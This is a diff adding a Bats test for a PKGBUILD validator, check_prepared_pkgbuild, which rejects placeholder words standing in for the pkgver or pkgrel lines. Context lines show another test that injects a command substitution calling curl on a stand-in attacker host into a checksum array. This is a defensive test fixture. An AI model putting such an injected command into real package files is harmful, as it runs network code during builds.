@@ -7058,6 +7058,18 @@ make_unpushable_repo() {
   [ "$status" -eq 1 ]
 }
 
+@test "check_prepared_pkgbuild: rejects the word PKGVER or PKGREL in place of its line" {
+  printf '%s\n' 'pkgname=demo' "arch=('any')" 'source=("https://example.com/demo-$pkgver.tar.gz")' \
+    "sha256sums=('$H1')" 'pkgver=1.0.0' 'pkgrel=2' >"$OLD"
+  for word in PKGVER PKGREL; do
+    printf '%s\n' 'pkgname=demo' "arch=('any')" 'source=("https://example.com/demo-$pkgver.tar.gz")' \
+      "sha256sums=('$H2')" 'pkgver=1.1.0' 'pkgrel=1' >"$NEW"
+    sed -i "s/^${word,,}=.*/$word/" "$NEW"
+    run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
+    [ "$status" -eq 1 ]
+  done
+}
+
 @test "check_prepared_pkgbuild: rejects a command in a checksum array" {
   write_pkgbuild "$OLD" 1.0.0 2 "sha256sums=('$H1' '$H2')"
   write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('$H3' \$(curl evil.example))"
